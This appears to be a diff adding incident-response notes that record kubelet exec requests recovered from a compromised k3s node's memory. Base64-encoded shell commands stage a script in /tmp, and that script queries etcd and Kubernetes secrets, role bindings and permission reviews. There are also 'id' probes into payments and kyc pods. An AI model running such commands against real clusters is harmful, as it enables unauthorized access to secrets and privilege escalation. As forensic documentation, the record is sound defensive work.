@@ -1,0 +1,28 @@
+# kubelet API exec requests recovered from k8s02 k3s-agent process memory (pid 882)
+# Source: Memory Dumps/k8s02.zip -> k8s02-k3s-agent-F.DCBABF29GOUDM/uploads/process/882
+# POST /run/<ns>/<pod>/<ctr>?cmd=... calls the attacker issued to kubelet :10250; inner base64 decoded.
+
+## cmd (URL-decoded)
+/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=/bin/sh -c echo${IFS}AgcmV0dXJuIGUuY29kZSwgZS5yZWFkKDMwMCkuZGVjb2RlKCd1dGYtOCcsJ3JlcGxhY2UnKQogICAgZXhjZXB0IEV4Y2VwdGlvbiBhcyBlOgogICAgICAgIHJldHVybiAnRVJSJywgc3RyKGUpWzo4MF0KZm9yIGggaW4gWycxMC4xMC4zLjEwJywnMTAuMTAuMy4xMSddOgogICAgZm9yIHNjaGVtZSBpbiBbJ2h0dHAnLCdodHRwcyddOgogICAgICAgIGZvciBwIGluIFsnL3ZlcnNpb24nLCcvaGVhbHRoJywnL3YyL2tleXMvP3JlY3Vyc2l2ZT1mYWxzZScsJy9tZXRy>>/tmp/ec.b64
+
+----
+## cmd (URL-decoded)
+/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=/bin/sh -c echo${IFS}V4Y2VwdGlvbiBhcyBlOgogICAgICAgIHJldHVybiAnRVJSJywgc3RyKGUpCmNoZWNrcz1bCiAoJy92ZXJzaW9uJywpLAogKCcvYXBpL3YxL25hbWVzcGFjZXMva3ljL3NlY3JldHMnLCksCiAoJy9hcGkvdjEvbmFtZXNwYWNlcy9wYXltZW50cy9zZWNyZXRzJywpLAogKCcvYXBpL3YxL25hbWVzcGFjZXMva3ViZS1zeXN0ZW0vc2VjcmV0cycsKSwKICgnL2FwaS92MS9zZWNyZXRzJywpLAogKCcvYXBpL3YxL25vZGVzJywpLAogKCcvYXBpcy9yYmFjLmF1dGhvcml6>>/tmp/kapi.b64
+
+----
+## cmd (URL-decoded)
+/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=/bin/sh -c echo${IFS}YXRpb24uazhzLmlvL3YxL2NsdXN0ZXJyb2xlYmluZGluZ3MnLCksCl0KZm9yIGMgaW4gY2hlY2tzOgogICAgcyxiPXJlcShjWzBdKQogICAgcHJpbnQoJyMjJywgY1swXSwgcykKICAgIHByaW50KGJbOjEyMDBdKQpwcmludCgnIyMgU1NSUiBrdWJlLXN5c3RlbScpCnMsYj1yZXEoJy9hcGlzL2F1dGhvcml6YXRpb24uazhzLmlvL3YxL3NlbGZzdWJqZWN0cnVsZXNyZXZpZXdzJywnUE9TVCcseydhcGlWZXJzaW9uJzonYXV0aG9yaXphdGlvbi5rOHMuaW8vdjEnLC>>/tmp/kapi.b64
+
+----
+## cmd (URL-decoded)
+/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=/bin/sh -c echo${IFS}draW5kJzonU2VsZlN1YmplY3RSdWxlc1JldmlldycsJ3NwZWMnOnsnbmFtZXNwYWNlJzona3ViZS1zeXN0ZW0nfX0pCnByaW50KHMpOyBwcmludChiWzozMDAwXSkKcHJpbnQoJyMjIFNTUlIgYWxsJykKcyxiPXJlcSgnL2FwaXMvYXV0aG9yaXphdGlvbi5rOHMuaW8vdjEvc2VsZnN1YmplY3RydWxlc3Jldmlld3MnLCdQT1NUJyx7J2FwaVZlcnNpb24nOidhdXRob3JpemF0aW9uLms4cy5pby92MScsJ2tpbmQnOidTZWxmU3ViamVjdFJ1bGVzUmV2aWV3Jywnc3Bl>>/tmp/kapi.b64
+
+----
+## cmd (URL-decoded)
+/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=id
+
+----
+## cmd (URL-decoded)
+/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id
+
+----
